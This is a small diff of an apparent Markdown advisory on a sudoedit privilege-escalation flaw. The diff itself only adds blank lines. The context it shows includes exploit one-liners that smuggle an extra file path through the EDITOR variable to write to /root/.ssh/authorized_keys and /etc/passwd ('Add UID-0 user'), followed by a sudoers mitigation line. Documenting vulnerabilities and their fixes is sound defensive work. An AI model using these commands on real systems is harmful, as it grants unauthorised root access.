@@ -41,6 +41,7 @@ EDITOR='vim -- /root/.ssh/authorized_keys' sudoedit /etc/custom/service.conf
 ```
 
 **High-value targets:**
+
 ```bash
 # Add UID-0 user
 EDITOR='vim -- /etc/passwd' sudoedit /etc/custom/service.conf
@@ -68,6 +69,7 @@ su sudoedit
 ## Mitigation
 
 **Pre-patch workaround** (add to sudoers):
+
 ```
 Defaults!SUDOEDIT env_delete+="SUDO_EDITOR VISUAL EDITOR"
 ```
